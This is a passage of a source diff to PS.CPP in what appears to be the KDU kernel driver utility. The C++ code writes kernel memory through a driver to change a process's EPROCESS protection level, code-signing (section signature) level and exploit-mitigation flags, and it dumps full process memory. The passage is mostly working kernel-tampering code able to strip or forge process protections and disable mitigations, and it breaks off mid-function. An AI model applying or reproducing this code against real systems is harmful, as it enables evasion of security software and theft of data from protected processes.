@@ -4,11 +4,11 @@
 *
 *  TITLE:       PS.CPP
 *
-*  VERSION:     1.50
+*  VERSION:     1.51
 *
-*  DATE:        19 Jul 2026
+*  DATE:        17 Dec 2026
 *
-*  Processes DKOM related routines.
+*  Process/Thread DKOM related routines.
 *
 * THIS CODE AND INFORMATION IS PROVIDED "AS IS" WITHOUT WARRANTY OF
 * ANY KIND, EITHER EXPRESSED OR IMPLIED, INCLUDING BUT NOT LIMITED
@@ -28,6 +28,115 @@ typedef BOOL(WINAPI* pfnMiniDumpWriteDump)(
     _In_opt_ PMINIDUMP_EXCEPTION_INFORMATION ExceptionParam,
     _In_opt_ PMINIDUMP_USER_STREAM_INFORMATION UserStreamParam,
     _In_opt_ PMINIDUMP_CALLBACK_INFORMATION CallbackParam);
+
+typedef struct _KDU_MITIGATION_FLAG_NAME {
+    ULONG Bit;
+    LPCSTR Name;
+} KDU_MITIGATION_FLAG_NAME;
+
+/*
+* EPROCESS->MitigationFlags (offset 0x750) — Win11 24H2/25H2/26H2 (build 26100+)
+*/
+static const KDU_MITIGATION_FLAG_NAME g_MitigationFlags1Names[] = {
+    { 0, "ControlFlowGuardEnabled" },
+    { 1, "ControlFlowGuardExportSuppressionEnabled" },
+    { 2, "ControlFlowGuardStrict" },
+    { 3, "DisallowStrippedImages" },
+    { 4, "ForceRelocateImages" },
+    { 5, "HighEntropyASLREnabled" },
+    { 6, "StackRandomizationDisabled" },
+    { 7, "ExtensionPointDisable" },
+    { 8, "DisableDynamicCode" },
+    { 9, "DisableDynamicCodeAllowOptOut" },
+    { 10, "DisableDynamicCodeAllowRemoteDowngrade" },
+    { 11, "AuditDisableDynamicCode" },
+    { 12, "DisallowWin32kSystemCalls" },
+    { 13, "AuditDisallowWin32kSystemCalls" },
+    { 14, "EnableFilteredWin32kAPIs" },
+    { 15, "AuditFilteredWin32kAPIs" },
+    { 16, "DisableNonSystemFonts" },
+    { 17, "AuditNonSystemFontLoading" },
+    { 18, "PreferSystem32Images" },
+    { 19, "ProhibitRemoteImageMap" },
+    { 20, "AuditProhibitRemoteImageMap" },
+    { 21, "ProhibitLowILImageMap" },
+    { 22, "AuditProhibitLowILImageMap" },
+    { 23, "SignatureMitigationOptIn" },
+    { 24, "AuditBlockNonMicrosoftBinaries" },
+    { 25, "AuditBlockNonMicrosoftBinariesAllowStore" },
+    { 26, "LoaderIntegrityContinuityEnabled" },
+    { 27, "AuditLoaderIntegrityContinuity" },
+    { 28, "EnableModuleTamperingProtection" },
+    { 29, "EnableModuleTamperingProtectionNoInherit" },
+    { 30, "RestrictIndirectBranchPrediction" },
+    { 31, "IsolateSecurityDomain" },
+};
+
+/*
+* EPROCESS->MitigationFlags2 (offset 0x754) — Win11 24H2/25H2/26H2 (build 26100+)
+*/
+static const KDU_MITIGATION_FLAG_NAME g_MitigationFlags2Names[] = {
+    { 0, "EnableExportAddressFilter" },
+    { 1, "AuditExportAddressFilter" },
+    { 2, "EnableExportAddressFilterPlus" },
+    { 3, "AuditExportAddressFilterPlus" },
+    { 4, "EnableRopStackPivot" },
+    { 5, "AuditRopStackPivot" },
+    { 6, "EnableRopCallerCheck" },
+    { 7, "AuditRopCallerCheck" },
+    { 8, "EnableRopSimExec" },
+    { 9, "AuditRopSimExec" },
+    { 10, "EnableImportAddressFilter" },
+    { 11, "AuditImportAddressFilter" },
+    { 12, "DisablePageCombine" },
+    { 13, "SpeculativeStoreBypassDisable" },
+    { 14, "CetUserShadowStacks" },
+    { 15, "AuditCetUserShadowStacks" },
+    { 16, "AuditCetUserShadowStacksLogged" },
+    { 17, "UserCetSetContextIpValidation" },
+    { 18, "AuditUserCetSetContextIpValidation" },
+    { 19, "AuditUserCetSetContextIpValidationLogged" },
+    { 20, "CetUserShadowStacksStrictMode" },
+    { 21, "BlockNonCetBinaries" },
+    { 22, "BlockNonCetBinariesNonEhcont" },
+    { 23, "AuditBlockNonCetBinaries" },
+    { 24, "AuditBlockNonCetBinariesLogged" },
+    { 25, "XtendedControlFlowGuard_Deprecated" },
+    { 26, "AuditXtendedControlFlowGuard_Deprecated" },
+    { 27, "PointerAuthUserIp" },
+    { 28, "AuditPointerAuthUserIp" },
+    { 29, "AuditPointerAuthUserIpLogged" },
+    { 30, "CetDynamicApisOutOfProcOnly" },
+    { 31, "UserCetSetContextIpValidationRelaxedMode" },
+};
+
+LPCSTR KDUGetMitigationFlagName(
+    _In_ INT Index,
+    _In_ ULONG Bit
+)
+{
+    const KDU_MITIGATION_FLAG_NAME* table;
+    SIZE_T count, i;
+
+    switch (Index) {
+    case 1:
+        table = g_MitigationFlags1Names;
+        count = RTL_NUMBER_OF(g_MitigationFlags1Names);
+        break;
+    case 2:
+        table = g_MitigationFlags2Names;
+        count = RTL_NUMBER_OF(g_MitigationFlags2Names);
+        break;
+    default:
+        return NULL;
+    }
+
+    for (i = 0; i < count; i++) {
+        if (table[i].Bit == Bit)
+            return table[i].Name;
+    }
+    return NULL;
+}
 
 BOOL KDUVerifyProviderCallbacksForOpenProcess(
     _In_ PKDU_CONTEXT Context
@@ -70,6 +179,144 @@ LPCSTR KDUGetProtectionSignerAsString(
     return (Signer <= PsProtectedSignerApp) ? signerStrings[Signer] : "Unknown Value";
 }
 
+LPCSTR KDUGetSectionSignatureLevelAsString(
+    _In_ ULONG Level
+)
+{
+    static LPCSTR levelStrings[] = {
+        "CiLevelUnchecked",
+        "CiLevelUnsigned",
+        "CiLevelEnterprise",
+        "CiLevelCustom1",
+        "CiLevelAuthenticode",
+        "CiLevelCustom2",
+        "CiLevelStore",
+        "CiLevelAntimalware",
+        "CiLevelMicrosoft",
+        "CiLevelCustom4",
+        "CiLevelCustom5",
+        "CiLevelDynCodeGen",
+        "CiLevelWindows",
+        "CiLevelWindowsPPL",
+        "CiLevelWindowsTcb",
+        "CiLevelCustom6"
+    };
+    return (Level <= CiLevelCustom6) ? levelStrings[Level] : "Unknown Level";
+}
+
+/*
+* KdupOpenProcessAndGetObject
+*
+* Purpose:
+*
+* Open target process with PROCESS_QUERY_LIMITED_INFORMATION access and
+* query the address of its kernel process object (EPROCESS).
+*
+*/
+BOOL KdupOpenProcessAndGetObject(
+    _In_ ULONG_PTR ProcessId,
+    _Out_ PHANDLE ProcessHandle,
+    _Out_ ULONG_PTR* ProcessObject
+)
+{
+    BOOL bResult = FALSE;
+    NTSTATUS ntStatus;
+    CLIENT_ID clientId;
+    OBJECT_ATTRIBUTES obja;
+
+    *ProcessHandle = NULL;
+    *ProcessObject = 0;
+
+    InitializeObjectAttributes(&obja, NULL, 0, 0, 0);
+
+    clientId.UniqueProcess = (HANDLE)ProcessId;
+    clientId.UniqueThread = NULL;
+
+    ntStatus = NtOpenProcess(ProcessHandle, PROCESS_QUERY_LIMITED_INFORMATION,
+        &obja, &clientId);
+
+    if (NT_SUCCESS(ntStatus)) {
+
+        printf_s("[+] Process with PID %llu opened (PROCESS_QUERY_LIMITED_INFORMATION)\r\n", ProcessId);
+
+        if (supQueryObjectFromHandle(*ProcessHandle, ProcessObject) && (*ProcessObject != 0)) {
+
+            printf_s("[+] Process object (EPROCESS) found, 0x%llX\r\n", *ProcessObject);
+            bResult = TRUE;
+
+        }
+        else {
+            supPrintfEvent(kduEventError,
+                "[!] Cannot query process object\r\n");
+
+            NtClose(*ProcessHandle);
+            *ProcessHandle = NULL;
+
+        }
+
+    }
+    else {
+        supShowHardError("[!] Cannot open target process", ntStatus);
+
+    }
+
+    return bResult;
+}
+
+/*
+* KdupReadEprocessField
+*
+* Purpose:
+*
+* Read an EPROCESS field of the given size through the provider
+* ReadKernelVM callback.
+*
+*/
+BOOL KdupReadEprocessField(
+    _In_ PKDU_CONTEXT Context,
+    _In_ ULONG_PTR VirtualAddress,
+    _In_ ULONG FieldSize,
+    _In_ ULONG InitialValue,
+    _Out_ PULONG FieldValue
+)
+{
+    ULONG fieldValue = InitialValue;
+    *FieldValue = 0;
+
+    if (!Context->Provider->Callbacks.ReadKernelVM(Context->DeviceHandle,
+        VirtualAddress,
+        &fieldValue,
+        FieldSize))
+    {
+        return FALSE;
+    }
+
+    *FieldValue = fieldValue;
+    return TRUE;
+}
+
+/*
+* KdupWriteEprocessField
+*
+* Purpose:
+*
+* Write an EPROCESS field of the given size through the provider
+* WriteKernelVM callback.
+*
+*/
+BOOL KdupWriteEprocessField(
+    _In_ PKDU_CONTEXT Context,
+    _In_ ULONG_PTR VirtualAddress,
+    _In_ ULONG FieldSize,
+    _In_ ULONG FieldValue
+)
+{
+    return Context->Provider->Callbacks.WriteKernelVM(Context->DeviceHandle,
+        VirtualAddress,
+        &FieldValue,
+        FieldSize);
+}
+
 /*
 * KDUDumpProcessMemory
 *
@@ -83,7 +330,7 @@ BOOL KDUDumpProcessMemory(
     _In_ HANDLE ProcessId
 )
 {
-    BOOL bResult = FALSE;
+    BOOL bResult = FALSE, bProcessOpen = FALSE;
     HMODULE dbgModule = NULL;
     HANDLE hFile = INVALID_HANDLE_VALUE;
     HANDLE processHandle = NULL;
@@ -126,8 +373,8 @@ BOOL KDUDumpProcessMemory(
             break;
         }
 
-        bResult = KDUOpenProcess(Context, ProcessId, PROCESS_ALL_ACCESS, &processHandle);
-        if (!bResult || processHandle == NULL) {
+        bProcessOpen = KDUOpenProcess(Context, ProcessId, PROCESS_ALL_ACCESS, &processHandle);
+        if (!bProcessOpen || processHandle == NULL) {
             supShowWin32Error("[!] Cannot open process", GetLastError());
             break;
         }
@@ -144,7 +391,7 @@ BOOL KDUDumpProcessMemory(
         }
 
         bResult = pMiniDumpWriteDump(processHandle,
-            0,
+            HandleToUlong(ProcessId),
             hFile,
             MiniDumpWithFullMemory,
             NULL,
@@ -211,18 +458,18 @@ BOOL KDURunCommandPPL(
 
     printf_s("[+] Created Process with PID %lu\r\n", pi.dwProcessId);
 
-    PS_PROTECTED_SIGNER signer;
-    PS_PROTECTED_TYPE type;
+    PROTECTION_INFO protInfo = {};
+    protInfo.ProtType = PPLProtection;
     if (HighestSigner) { // the highest observed protection is WinTcb(6)/ProtectedLight(1)
-        signer = PsProtectedSignerWinTcb;
-        type = PsProtectedTypeProtectedLight;
+        protInfo.Protection.PsProtection.Signer = PsProtectedSignerWinTcb;
+        protInfo.Protection.PsProtection.Type = PsProtectedTypeProtectedLight;
     }
     else {
-        signer = PsProtectedSignerAntimalware;
-        type = PsProtectedTypeProtectedLight;
+        protInfo.Protection.PsProtection.Signer = PsProtectedSignerAntimalware;
+        protInfo.Protection.PsProtection.Type = PsProtectedTypeProtectedLight;
     }
 
-    if (!KDUControlProcessProtections(Context, pi.dwProcessId, signer, type)) {
+    if (!KDUControlProcessProtections(Context, pi.dwProcessId, &protInfo)) {
         supShowWin32Error("[!] Failed to set process as PPL", GetLastError());
         TerminateProcess(pi.hProcess, 0);
         CloseHandle(pi.hProcess);
@@ -247,21 +494,6 @@ BOOL KDURunCommandPPL(
     CloseHandle(pi.hThread);
 
     return TRUE;
-}
-
-/*
-* KDUUnprotectProcess
-*
-* Purpose:
-*
-* Modify process object to remove PsProtectedProcess access restrictions.
-*
-*/
-BOOL KDUUnprotectProcess(
-    _In_ PKDU_CONTEXT Context,
-    _In_ ULONG_PTR ProcessId)
-{
-    return KDUControlProcessProtections(Context, ProcessId, PsProtectedSignerNone, PsProtectedTypeNone);
 }
 
 /*
@@ -307,11 +539,33 @@ VOID printProtection(
 }
 
 /*
+* printSectionSignatureLevel
+*
+* Purpose:
+*
+* Print process SectionSignatureLevel with string descriptions.
+*
+*/
+VOID printSectionSignatureLevel(
+    _In_ ULONG Buffer
+)
+{
+    printf_s("\tSectionSignatureLevel: %lu (%s)\r\n",
+        Buffer & 0xFF,
+        KDUGetSectionSignatureLevelAsString(Buffer & 0xFF));
+}
+
+/*
 * printMitigationFlags
 *
 * Purpose:
 *
-* Print ProcessMitigationsFlags2 value.
+* Decode and print a PS_MITIGATION_OPTIONS_MAP word with flag names.
+* Index 1 = EPROCESS->MitigationFlags, Index 2 = EPROCESS->MitigationFlags2.
+*
+* The table below matches Win11 24H2 / 25H2 / 26H2 (build 26100+).
+* Older builds (15063..19041) use a different bit layout and will
+* need a build-keyed variant if full support is required.
 *
 */
 VOID printMitigationFlags(
@@ -319,8 +573,33 @@ VOID printMitigationFlags(
     _In_ ULONG Buffer
 )
 {
-    // PS_MITIGATION* PsMitigation = (PS_MITIGATION*)&Buffer; // TODO parse?
-    printf_s("\tPsMitigationFlags%i: 0x%lX\r\n", Index, Buffer);
+    LPCSTR header;
+
+    if (Index == 2)
+        header = "EPROCESS->MitigationFlags2";
+    else
+        header = "EPROCESS->MitigationFlags";
+
+    printf_s("\t%s: 0x%08lX\r\n", header, Buffer);
+
+    if (Buffer == 0) {
+        printf_s("\t\t(none)\r\n");
+        return;
+    }
+
+    for (ULONG bit = 0; bit < 32; bit++) {
+
+        if ((Buffer & (1UL << bit)) == 0)
+            continue;
+
+        LPCSTR name = KDUGetMitigationFlagName(Index, bit);
+        if (name != NULL) {
+            printf_s("\t\t[bit %2lu] %s\r\n", bit, name);
+        }
+        else {
+            printf_s("\t\t[bit %2lu] <unknown>\r\n", bit);
+        }
+    }
 }
 
 /*
@@ -338,6 +617,7 @@ BOOL KDUGetEprocessOffsets(
 )
 {
     Offsets->PsProtectionOffset = 0;
+    Offsets->SectionSignatureLevel = 0;
     Offsets->MitigationFlags1Offset = 0;
     Offsets->MitigationFlags2Offset = 0;
     Offsets->ObjectTableOffset = 0;
@@ -347,40 +627,48 @@ BOOL KDUGetEprocessOffsets(
 
     case NT_WIN8_BLUE:
         Offsets->PsProtectionOffset = PsProtectionOffset_9600;
+        Offsets->SectionSignatureLevel = SectionSignatureLevelOffset_9600;
         break;
 
     case NT_WIN10_THRESHOLD1:
         Offsets->PsProtectionOffset = PsProtectionOffset_10240;
+        Offsets->SectionSignatureLevel = SectionSignatureLevelOffset_10240;
         break;
 
     case NT_WIN10_THRESHOLD2:
         Offsets->PsProtectionOffset = PsProtectionOffset_10586;
+        Offsets->SectionSignatureLevel = SectionSignatureLevelOffset_10586;
         break;
 
     case NT_WIN10_REDSTONE1:
         Offsets->PsProtectionOffset = PsProtectionOffset_14393;
+        Offsets->SectionSignatureLevel = SectionSignatureLevelOffset_14393;
         break;
 
     case NT_WIN10_REDSTONE2:
         Offsets->PsProtectionOffset = PsProtectionOffset_15063;
+        Offsets->SectionSignatureLevel = SectionSignatureLevelOffset_15063;
         break;
 
     case NT_WIN10_REDSTONE3:
     case NT_WIN10_REDSTONE4:
         Offsets->PsProtectionOffset = PsProtectionOffset_15063;
+        Offsets->SectionSignatureLevel = SectionSignatureLevelOffset_15063;
         Offsets->MitigationFlags1Offset = PsMitigationFlags1Offset_RS3;
         Offsets->MitigationFlags2Offset = PsMitigationFlags2Offset_RS3;
         break;
 
     case NT_WIN10_REDSTONE5:
         Offsets->PsProtectionOffset = PsProtectionOffset_15063;
+        Offsets->SectionSignatureLevel = SectionSignatureLevelOffset_15063;
         Offsets->MitigationFlags1Offset = PsMitigationFlags1Offset_RS5;
         Offsets->MitigationFlags2Offset = PsMitigationFlags2Offset_RS5;
         break;
 
     case NT_WIN10_19H1:
     case NT_WIN10_19H2:
-        Offsets->PsProtectionOffset = PsProtectionOffset_15063;
+        Offsets->PsProtectionOffset = PsProtectionOffset_18362;
+        Offsets->SectionSignatureLevel = SectionSignatureLevelOffset_18362;
         Offsets->MitigationFlags1Offset = PsMitigationFlags1Offset_18362;
         Offsets->MitigationFlags2Offset = PsMitigationFlags2Offset_18362;
         break;
@@ -395,6 +683,7 @@ BOOL KDUGetEprocessOffsets(
     case NT_WIN11_22H2:
     case NT_WIN11_23H2:
         Offsets->PsProtectionOffset = PsProtectionOffset_19041;
+        Offsets->SectionSignatureLevel = SectionSignatureLevelOffset_19041;
         Offsets->MitigationFlags1Offset = PsMitigationFlags1Offset_19041;
         Offsets->MitigationFlags2Offset = PsMitigationFlags2Offset_19041;
         Offsets->ObjectTableOffset = ObjectTableOffset_19041;
@@ -402,7 +691,9 @@ BOOL KDUGetEprocessOffsets(
 
     case NT_WIN11_24H2:
     case NT_WIN11_25H2:
+    case NT_WIN11_26H2:
         Offsets->PsProtectionOffset = PsProtectionOffset_26100;
+        Offsets->SectionSignatureLevel = SectionSignatureLevelOffset_26100;
         Offsets->MitigationFlags1Offset = PsMitigationFlags1Offset_26100;
         Offsets->MitigationFlags2Offset = PsMitigationFlags2Offset_26100;
         Offsets->ObjectTableOffset = ObjectTableOffset_26100;
@@ -439,108 +730,120 @@ BOOL KDUVerifyProviderCallbacksForPsPatch(
 BOOL KDUControlProcessProtections(
     _In_ PKDU_CONTEXT Context,
     _In_ ULONG_PTR ProcessId,
-    _In_ PS_PROTECTED_SIGNER PsProtectionSigner,
-    _In_ PS_PROTECTED_TYPE PsProtectionType)
+    _In_ PROTECTION_INFO* ProtectionInfo)
 {
-    BOOL       bResult = FALSE;
-    ULONG      Buffer;
-    NTSTATUS   ntStatus;
-    ULONG_PTR  ProcessObject = 0, VirtualAddress = 0;
-    HANDLE     hProcess = NULL;
+    BOOL                        bResult = FALSE;
+    ULONG                       Buffer;
+    ULONG_PTR                   ProcessObject = 0, VirtualAddress = 0;
+    HANDLE                      hProcess = NULL;
+    PCCH                        infoString;
+    PS_PROTECTED_SIGNER         PsProtectionSigner = PsProtectedSignerNone;
+    PS_PROTECTED_TYPE           PsProtectionType = PsProtectedTypeNone;
+    PS_SECTION_SIGNATURE_LEVEL  SectionSignatureLevel = CiLevelUnchecked;
+    KDU_EPROCESS_OFFSETS        offsets;
 
-    KDU_EPROCESS_OFFSETS offsets;
-    CLIENT_ID clientId;
-    OBJECT_ATTRIBUTES obja;
+    if (!ProtectionInfo) {
+        return FALSE;
+    }
+
+    infoString = (ProtectionInfo->ProtType == PPLProtection) ? "PS_PROTECTION" : "SECTION_SIGNATURE";
+
+    if (ProtectionInfo->ProtType == PPLProtection) {
+        if (ProtectionInfo->Protection.PsProtection.Type > PsProtectedTypeProtected || ProtectionInfo->Protection.PsProtection.Signer > PsProtectedSignerApp) {
+            supPrintfEvent(kduEventError,
+                "[!] Invalid ps protection info\r\n");
+            return FALSE;
+        }
+        PsProtectionSigner = (PS_PROTECTED_SIGNER)ProtectionInfo->Protection.PsProtection.Signer;
+        PsProtectionType = (PS_PROTECTED_TYPE)ProtectionInfo->Protection.PsProtection.Type;
+    }
+    else if (ProtectionInfo->ProtType == SectionSigningProtection) {
+        if (ProtectionInfo->Protection.SectionSignature.SignatureLevel > CiLevelCustom6) {
+            supPrintfEvent(kduEventError,
+                "[!] Invalid section signature level\r\n");
+            return FALSE;
+        }
+        SectionSignatureLevel = (PS_SECTION_SIGNATURE_LEVEL)ProtectionInfo->Protection.SectionSignature.SignatureLevel;
+    }
+    else {
+        supPrintfEvent(kduEventError,
+            "[!] Invalid protection type\r\n");
+        return FALSE;
+    }
 
     if (!KDUVerifyProviderCallbacksForPsPatch(Context))
         return FALSE;
 
     FUNCTION_ENTER_MSG(__FUNCTION__);
 
-    InitializeObjectAttributes(&obja, NULL, 0, 0, 0);
+    if (KdupOpenProcessAndGetObject(ProcessId, &hProcess, &ProcessObject)) {
 
-    clientId.UniqueProcess = (HANDLE)ProcessId;
-    clientId.UniqueThread = NULL;
+        if (!KDUGetEprocessOffsets(Context->NtBuildNumber, &offsets) ||
+            (ProtectionInfo->ProtType == PPLProtection && offsets.PsProtectionOffset == 0) ||
+            (ProtectionInfo->ProtType == SectionSigningProtection && offsets.SectionSignatureLevel == 0))
+        {
+            supPrintfEvent(kduEventError,
+                "[!] Unsupported WinNT version\r\n");
 
-    ntStatus = NtOpenProcess(&hProcess, PROCESS_QUERY_LIMITED_INFORMATION,
-        &obja, &clientId);
+        }
+        else {
 
-    if (NT_SUCCESS(ntStatus)) {
-
-        printf_s("[+] Process with PID %llu opened (PROCESS_QUERY_LIMITED_INFORMATION)\r\n", ProcessId);
-        bResult = supQueryObjectFromHandle(hProcess, &ProcessObject);
-
-        if (bResult && (ProcessObject != 0)) {
-
-            printf_s("[+] Process object (EPROCESS) found, 0x%llX\r\n", ProcessObject);
-
-            if (!KDUGetEprocessOffsets(Context->NtBuildNumber, &offsets) ||
-                offsets.PsProtectionOffset == 0)
-            {
-                supPrintfEvent(kduEventError,
-                    "[!] Unsupported WinNT version\r\n");
-
+            switch (ProtectionInfo->ProtType) {
+            case PPLProtection:
+                VirtualAddress = PTR_AT_OFFSET(ProcessObject, offsets.PsProtectionOffset);
+                break;
+            case SectionSigningProtection:
+            default:
+                VirtualAddress = PTR_AT_OFFSET(ProcessObject, offsets.SectionSignatureLevel);
+                break;
             }
-            else {
 
-                VirtualAddress = EPROCESS_TO_PROTECTION(ProcessObject, offsets.PsProtectionOffset);
+            printf_s("[+] EPROCESS->%s, 0x%llX\r\n", infoString, VirtualAddress);
 
-                printf_s("[+] EPROCESS->PS_PROTECTION, 0x%llX\r\n", VirtualAddress);
+            Buffer = 0;
 
-                Buffer = 0;
+            if (KdupReadEprocessField(Context, VirtualAddress, sizeof(UCHAR), 0, &Buffer)) {
 
-                if (Context->Provider->Callbacks.ReadKernelVM(Context->DeviceHandle,
-                    VirtualAddress,
-                    &Buffer,
-                    sizeof(ULONG)))
-                {
-                    printf_s("[+] Kernel memory read at %p succeeded\r\n", (void*)VirtualAddress);
+                printf_s("[+] Kernel memory read at %p succeeded\r\n", (void*)VirtualAddress);
+
+                switch (ProtectionInfo->ProtType) {
+                case PPLProtection:
                     printProtection(Buffer);
-
                     Buffer = (Buffer & 0xFFFFFF00) | ((PsProtectionSigner << 4) | (PsProtectionType & 0x7));
+                    break;
+                case SectionSigningProtection:
+                default:
+                    printSectionSignatureLevel(Buffer);
+                    Buffer = (Buffer & 0xFFFFFF00) | (SectionSignatureLevel & 0xFF);
+                    break;
+                }
 
-                    bResult = Context->Provider->Callbacks.WriteKernelVM(Context->DeviceHandle,
-                        VirtualAddress,
-                        &Buffer,
-                        sizeof(UCHAR));
+                bResult = KdupWriteEprocessField(Context, VirtualAddress, sizeof(UCHAR), Buffer);
+                if (bResult) {
+                    printf_s("[+] Process object modified\r\n");
 
-                    if (bResult) {
-                        printf_s("[+] Process object modified\r\n");
-
-                        ULONG verifyBuf = 0;
-                        if (Context->Provider->Callbacks.ReadKernelVM(Context->DeviceHandle,
-                            VirtualAddress,
-                            &verifyBuf,
-                            sizeof(UCHAR)))
-                        {
-                            printf_s("[+] Kernel memory read at %p succeeded\r\n", (void*)VirtualAddress);
-                            printf_s("\tNew PsProtection: 0x%02X\r\n", verifyBuf & 0xff);
+                    ULONG verifyBuf = 0;
+                    if (KdupReadEprocessField(Context, VirtualAddress, sizeof(UCHAR), 0, &verifyBuf)) {
+                        printf_s("[+] Kernel memory read at %p succeeded\r\n", (void*)VirtualAddress);
+                        printf_s("\tNew %s: 0x%02X\r\n", infoString, verifyBuf & 0xff);
+                        if (ProtectionInfo->ProtType == PPLProtection) {
                             printProtection(verifyBuf);
                         }
-                    }
-                    else {
-
-                        supPrintfEvent(kduEventError,
-                            "[!] Cannot modify process object\r\n");
-
+                        else if (ProtectionInfo->ProtType == SectionSigningProtection) {
+                            printSectionSignatureLevel(verifyBuf);
+                        }
                     }
                 }
                 else {
-
-                    supPrintfEvent(kduEventError,
-                        "[!] Cannot read kernel memory\r\n");
-
+                    supPrintfEvent(kduEventError, "[!] Cannot modify process object\r\n");
                 }
             }
+            else {
+                supPrintfEvent(kduEventError, "[!] Cannot read kernel memory\r\n");
+            }
         }
-        else {
-            supPrintfEvent(kduEventError,
-                "[!] Cannot query process object\r\n");
-        }
+
         NtClose(hProcess);
-    }
-    else {
-        supShowHardError("[!] Cannot open target process", ntStatus);
     }
 
     FUNCTION_LEAVE_MSG(__FUNCTION__);
@@ -562,151 +865,99 @@ BOOL KDUControlProcessMitigationFlags(
     _In_ ULONG PsNewMitigations,
     _In_ INT TargetedFlags)
 {
-    BOOL       bResult1 = TRUE;
-    BOOL       bResult2 = TRUE;
+    BOOL       bResult = FALSE;
+    BOOL       bResult1, bResult2;
     ULONG      Buffer1, Buffer2;
-    NTSTATUS   ntStatus;
     ULONG_PTR  ProcessObject = 0, VirtualAddress1 = 0, VirtualAddress2 = 0;
     HANDLE     hProcess = NULL;
 
     KDU_EPROCESS_OFFSETS offsets;
-    CLIENT_ID clientId;
-    OBJECT_ATTRIBUTES obja;
 
     if (!KDUVerifyProviderCallbacksForPsPatch(Context))
         return FALSE;
 
     FUNCTION_ENTER_MSG(__FUNCTION__);
 
-    InitializeObjectAttributes(&obja, NULL, 0, 0, 0);
+    if (KdupOpenProcessAndGetObject(ProcessId, &hProcess, &ProcessObject)) {
 
-    clientId.UniqueProcess = (HANDLE)ProcessId;
-    clientId.UniqueThread = NULL;
+        if (!KDUGetEprocessOffsets(Context->NtBuildNumber, &offsets) ||
+            offsets.MitigationFlags1Offset == 0 ||
+            offsets.MitigationFlags2Offset == 0)
+        {
 
-    ntStatus = NtOpenProcess(&hProcess, PROCESS_QUERY_LIMITED_INFORMATION,
-        &obja, &clientId);
+            supPrintfEvent(kduEventError,
+                "[!] Unsupported WinNT version\r\n");
 
-    if (NT_SUCCESS(ntStatus)) {
-
-        printf_s("[+] Process with PID %llu opened (PROCESS_QUERY_LIMITED_INFORMATION)\r\n", ProcessId);
-        bResult1 = supQueryObjectFromHandle(hProcess, &ProcessObject);
-
-        if (bResult1 && (ProcessObject != 0)) {
-
-            printf_s("[+] Process object (EPROCESS) found, 0x%llX\r\n", ProcessObject);
-
-            if (!KDUGetEprocessOffsets(Context->NtBuildNumber, &offsets) ||
-                offsets.MitigationFlags1Offset == 0 ||
-                offsets.MitigationFlags2Offset == 0)
-            {
-
-                supPrintfEvent(kduEventError,
-                    "[!] Unsupported WinNT version\r\n");
-
-            }
-            else {
-
-                VirtualAddress1 = EPROCESS_TO_MITIGATIONFLAGS(ProcessObject, offsets.MitigationFlags1Offset);
-                VirtualAddress2 = EPROCESS_TO_MITIGATIONFLAGS(ProcessObject, offsets.MitigationFlags2Offset);
-
-                printf_s("[+] EPROCESS->PS_MITIGATION_FLAGS1, 0x%llX\r\n", VirtualAddress1);
-                printf_s("[+] EPROCESS->PS_MITIGATION_FLAGS2, 0x%llX\r\n", VirtualAddress2);
-
-                Buffer1 = Buffer2 = 0;
-
-                bResult1 = Context->Provider->Callbacks.ReadKernelVM(Context->DeviceHandle,
-                    VirtualAddress1,
-                    &Buffer1,
-                    sizeof(ULONG));
-
-                bResult2 = Context->Provider->Callbacks.ReadKernelVM(Context->DeviceHandle,
-                    VirtualAddress2,
-                    &Buffer2,
-                    sizeof(ULONG));
-
-                if (bResult1 && bResult2)
-                {
-                    printf_s("[+] Kernel memory read at %p succeeded\r\n", (void*)VirtualAddress1);
-                    printMitigationFlags(1, Buffer1);
-                    printf_s("[+] Kernel memory read at %p succeeded\r\n", (void*)VirtualAddress2);
-                    printMitigationFlags(2, Buffer2);
-
-                    Buffer1 = Buffer2 = PsNewMitigations;
-
-                    if (TargetedFlags & PS_MITIGATION_FLAGS1) {
-                        printf_s("[+] Overwriting MitigationFlags1\r\n");
-                        bResult1 = Context->Provider->Callbacks.WriteKernelVM(Context->DeviceHandle,
-                            VirtualAddress1,
-                            &Buffer1,
-                            sizeof(ULONG));
-                    }
-                    else {
-                        bResult1 = TRUE;
-                    }
-
-                    if (TargetedFlags & PS_MITIGATION_FLAGS2) {
-                        printf_s("[+] Overwriting MitigationFlags2\r\n");
-                        bResult2 = Context->Provider->Callbacks.WriteKernelVM(Context->DeviceHandle,
-                            VirtualAddress2,
-                            &Buffer2,
-                            sizeof(ULONG));
-                    }
-                    else {
-                        bResult2 = TRUE;
-                    }
-
-                    if (bResult1 && bResult2) {
-                        printf_s("[+] Process object(s) modified\r\n");
-
-                        ULONG verifyBuf1 = 0xDEADBEEF; // if DEADBEEF is in output, read failed, this is a sanity check
-                        if (Context->Provider->Callbacks.ReadKernelVM(Context->DeviceHandle,
-                            VirtualAddress1,
-                            &verifyBuf1,
-                            sizeof(ULONG)))
-                        {
-                            printf_s("[+] Kernel memory read at %p succeeded\r\n", (void*)VirtualAddress1);
-                            printMitigationFlags(1, verifyBuf1);
-                        }
-
-                        ULONG verifyBuf2 = 0xDEADBEEF;
-                        if (Context->Provider->Callbacks.ReadKernelVM(Context->DeviceHandle,
-                            VirtualAddress2,
-                            &verifyBuf2,
-                            sizeof(ULONG)))
-                        {
-                            printf_s("[+] Kernel memory read at %p succeeded\r\n", (void*)VirtualAddress2);
-                            printMitigationFlags(2, verifyBuf2);
-                        }
-
-                    }
-                    else {
-
-                        supPrintfEvent(kduEventError,
-                            "[!] Cannot modify process object\r\n");
-
-                    }
-                }
-                else {
-
-                    supPrintfEvent(kduEventError,
-                        "[!] Cannot read kernel memory\r\n");
-
-                }
-            }
         }
         else {
-            supPrintfEvent(kduEventError,
-                "[!] Cannot query process object\r\n");
+
+            VirtualAddress1 = PTR_AT_OFFSET(ProcessObject, offsets.MitigationFlags1Offset);
+            VirtualAddress2 = PTR_AT_OFFSET(ProcessObject, offsets.MitigationFlags2Offset);
+
+            printf_s("[+] EPROCESS->PS_MITIGATION_FLAGS1, 0x%llX\r\n", VirtualAddress1);
+            printf_s("[+] EPROCESS->PS_MITIGATION_FLAGS2, 0x%llX\r\n", VirtualAddress2);
+
+            Buffer1 = Buffer2 = 0;
+
+            bResult1 = KdupReadEprocessField(Context, VirtualAddress1, sizeof(ULONG), 0, &Buffer1);
+            bResult2 = KdupReadEprocessField(Context, VirtualAddress2, sizeof(ULONG), 0, &Buffer2);
+            if (bResult1 && bResult2)
+            {
+                printf_s("[+] Kernel memory read at %p succeeded\r\n", (void*)VirtualAddress1);
+                printMitigationFlags(1, Buffer1);
